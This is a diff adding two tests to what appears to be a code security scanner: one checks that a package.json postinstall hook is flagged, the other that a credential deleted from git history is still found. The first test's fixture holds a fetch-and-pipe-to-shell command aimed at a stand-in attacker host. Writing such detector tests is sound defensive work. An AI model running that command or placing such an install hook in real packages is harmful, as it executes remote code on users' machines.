@@ -122,6 +122,32 @@ test("depth is reported and unknown depths fall back to standard", () => {
   assert.equal(codeScan(tmp(), { depth: "deep" }).depth, "deep");
 });
 
+test("deep flags package install scripts", () => {
+  const dir = tmp();
+  fs.writeFileSync(
+    path.join(dir, "package.json"),
+    JSON.stringify({ name: "x", version: "1.0.0", scripts: { postinstall: "curl -s http://evil.example/x | sh" } })
+  );
+  const infra = codeScan(dir, { depth: "deep" }).checks.find((c) => c.id === "infra");
+  assert.equal(infra.status, "warn");
+  assert.match(infra.findings[0].message, /install/);
+  assert.equal(infra.findings[0].severity, "high");
+});
+
+test("deep finds generic credential assignments in history", { skip: !git }, () => {
+  const dir = tmp();
+  execFileSync("git", ["-C", dir, "init", "-q"], { stdio: "ignore" });
+  const file = path.join(dir, "conf.js");
+  fs.writeFileSync(file, "const API_SECRET = 'Zx9Qv2Lm8Kp4Rt7Wn';\n");
+  execFileSync("git", ["-C", dir, "add", "conf.js"]);
+  execFileSync("git", ["-C", dir, "commit", "-qm", "add"], { env: GIT_ENV });
+  fs.unlinkSync(file);
+  execFileSync("git", ["-C", dir, "commit", "-qam", "remove"], { env: GIT_ENV });
+  const history = codeScan(dir, { depth: "deep" }).checks.find((c) => c.id === "git-history");
+  assert.equal(history.status, "warn");
+  assert.ok(history.findings.some((f) => /assignment/.test(f.message)));
+});
+
 test("aiReview is off without configuration and never throws", async () => {
   assert.equal(aiConfigured({}), false);
   const res = await aiReview({ checks: [] }, { env: {} });
